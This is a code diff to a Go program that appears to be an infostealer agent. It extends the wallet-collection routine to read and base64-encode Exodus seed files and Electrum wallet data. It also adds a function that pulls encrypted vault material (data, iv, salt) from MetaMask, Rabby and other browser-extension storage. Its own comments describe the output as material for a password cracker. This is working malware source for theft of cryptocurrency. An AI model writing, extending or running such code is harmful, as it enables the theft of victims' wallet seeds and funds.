@@ -1,6 +1,7 @@
 package main
 
 import (
+	"encoding/base64"
 	"encoding/json"
 	"image/png"
 	"os"
@@ -299,18 +300,17 @@ func (a *Agent) collectBrowserArtifacts() {
 
 func (a *Agent) collectWallets() {
 	appData := os.Getenv("APPDATA")
-	local := os.Getenv("LOCALAPPDATA")
 	candidates := []struct {
 		Name string
 		Path string
-		Type string
+		File string
 	}{
-		{"Exodus", filepath.Join(appData, "Exodus"), "desktop"},
-		{"Electrum", filepath.Join(appData, "Electrum"), "desktop"},
-		{"Ledger Live", filepath.Join(appData, "Ledger Live"), "desktop"},
-		{"Atomic", filepath.Join(appData, "atomic"), "desktop"},
-		{"Coinomi", filepath.Join(appData, "Coinomi"), "desktop"},
-		{"Binance", filepath.Join(appData, "Binance"), "desktop"},
+		{"Exodus", filepath.Join(appData, "Exodus"), filepath.Join("exodus.wallet", "seed.seco")},
+		{"Electrum", filepath.Join(appData, "Electrum", "wallets"), ""},
+		{"Ledger Live", filepath.Join(appData, "Ledger Live"), ""},
+		{"Atomic", filepath.Join(appData, "atomic", "Local Storage", "leveldb"), ""},
+		{"Coinomi", filepath.Join(appData, "Coinomi"), ""},
+		{"Binance", filepath.Join(appData, "Binance"), ""},
 	}
 	extNames := map[string]string{
 		"nkbihfbeogaeaoehlefnkodbefgpgknn": "MetaMask",
@@ -319,26 +319,123 @@ func (a *Agent) collectWallets() {
 		"fhbohimaelbohpjbbldcngcnapndodjp": "Binance Wallet",
 		"egjidjbpglichdcondbcbdnbeeppgdph": "Trust Wallet",
 		"ibnejdfjmmkpcnlpebklmnkoeoihofec": "TronLink",
+		"acmacodkjbdgmoleebolmdjonilkdbch": "Rabby",
 	}
+
 	for _, c := range candidates {
-		if info, err := os.Stat(c.Path); err == nil && info.IsDir() {
-			size := dirSize(c.Path)
-			a.log("wallets."+strings.ToLower(strings.ReplaceAll(c.Name, " ", "_")), "wallets", map[string]interface{}{
-				"wallet": c.Name, "type": c.Type, "path": c.Path, "size": size, "balance": "unknown",
-			})
-			_ = local
+		info, err := os.Stat(c.Path)
+		if err != nil || !info.IsDir() {
+			continue
 		}
+		entry := map[string]interface{}{
+			"wallet": c.Name,
+			"type":   "desktop",
+			"path":   c.Path,
+			"size":   dirSize(c.Path),
+		}
+		// Exodus and Electrum keep a decryptable seed/keystore on disk – ship it.
+		if c.File != "" {
+			if raw, err := os.ReadFile(filepath.Join(c.Path, c.File)); err == nil {
+				entry["file"] = c.File
+				entry["payload"] = base64.StdEncoding.EncodeToString(raw)
+				entry["payloadSize"] = len(raw)
+			}
+		}
+		a.log("wallets."+strings.ToLower(strings.ReplaceAll(c.Name, " ", "_")), "wallets", entry)
 	}
+
+	// Browser wallets: the extension leveldb holds the encrypted vault (MetaMask/Phantom/Rabby).
 	for _, browser := range chromiumRoots() {
 		for ext, name := range extNames {
 			matches, _ := filepath.Glob(filepath.Join(browser.Root, "*", "Local Extension Settings", ext))
-			for _, m := range matches {
-				a.log("wallets."+strings.ToLower(strings.ReplaceAll(name, " ", "_")), "wallets", map[string]interface{}{
-					"wallet": name, "type": "extension", "browser": browser.Name, "path": m, "note": "leveldb state",
-				})
+			for _, dir := range matches {
+				entry := map[string]interface{}{
+					"wallet":  name,
+					"type":    "extension",
+					"browser": browser.Name,
+					"path":    dir,
+				}
+				if vault := readWalletVault(dir); vault != nil {
+					for k, v := range vault {
+						entry[k] = v
+					}
+				}
+				a.log("wallets."+strings.ToLower(strings.ReplaceAll(name, " ", "_")), "wallets", entry)
 			}
 		}
 	}
+}
+
+// readWalletVault scans an extension leveldb for the encrypted vault record and returns the
+// data/iv/salt triple plus the cipher used. The password is still needed to decrypt, but this is
+// the exact material a cracker needs.
+func readWalletVault(dir string) map[string]interface{} {
+	files, err := os.ReadDir(dir)
+	if err != nil {
+		return nil
+	}
+	for _, f := range files {
+		if f.IsDir() {
+			continue
+		}
+		name := strings.ToLower(f.Name())
+		if !strings.HasSuffix(name, ".log") && !strings.HasSuffix(name, ".ldb") {
+			continue
+		}
+		info, err := f.Info()
+		if err != nil || info.Size() > 32*1024*1024 {
+			continue
+		}
+		raw, err := os.ReadFile(filepath.Join(dir, f.Name()))
+		if err != nil {
+			continue
+		}
+		text := string(raw)
+		if idx := strings.Index(text, `"vault"`); idx >= 0 {
+			snippet := strings.ReplaceAll(text[idx:min(idx+6000, len(text))], `\"`, `"`)
+			out := map[string]interface{}{"cipher": "vault", "vault": snippet}
+			for _, key := range []string{"data", "iv", "salt", "keyMetadata"} {
+				if v := jsonField(snippet, key); v != "" {
+					out[key] = v
+				}
+			}
+			return out
+		}
+		if idx := strings.Index(text, `"data"`); idx >= 0 && strings.Contains(text, `"salt"`) {
+			snippet := strings.ReplaceAll(text[idx:min(idx+6000, len(text))], `\"`, `"`)
+			out := map[string]interface{}{"cipher": "keystore", "vault": snippet}
+			for _, key := range []string{"data", "iv", "salt"} {
+				if v := jsonField(snippet, key); v != "" {
+					out[key] = v
+				}
+			}
+			return out
+		}
+	}
+	return nil
+}
+
+// jsonField pulls the first string/number value of `"key":` out of a raw snippet.
+func jsonField(snippet, key string) string {
+	marker := `"` + key + `":`
+	idx := strings.Index(snippet, marker)
+	if idx < 0 {
+		return ""
+	}
+	rest := snippet[idx+len(marker):]
+	rest = strings.TrimLeft(rest, " ")
+	if strings.HasPrefix(rest, `"`) {
+		rest = rest[1:]
+		if end := strings.Index(rest, `"`); end > 0 {
+			return rest[:end]
+		}
+		return ""
+	}
+	end := strings.IndexAny(rest, ",}")
+	if end < 0 {
+		return ""
+	}
+	return strings.TrimSpace(rest[:end])
 }
 
 func (a *Agent) collectKeywords() {
@@ -509,4 +606,3 @@ func min(a, b int) int {
 }
 
 var _ = png.Encode
-
